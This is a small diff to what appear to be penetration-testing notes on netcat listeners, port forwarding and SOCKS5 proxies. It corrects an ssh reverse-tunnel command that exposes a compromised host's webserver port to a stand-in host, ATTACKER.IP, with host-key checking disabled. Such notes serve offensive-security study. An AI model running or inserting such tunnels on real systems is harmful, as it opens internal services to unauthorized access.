@@ -9,7 +9,7 @@
   * Check netcat listener for a connection
 
 # Port Forwarding 
-  * ```bash ssh -o StrictHostKeyChecking=no -T -R LPORT:localhost:WebserverPort; no_passwd_user@ATTACKER.IP -i  no_passwd_user```  
+  * ```bash ssh -o StrictHostKeyChecking=no -T -R LPORT:localhost:WebserverPort no_passwd_user@ATTACKER.IP -i  no_passwd_user```  
 
 # SOCKS5 Proxy
   * A SOCKS5 proxy is a private alternative to a VPN that protects the traffic within a specific source, such as an application.
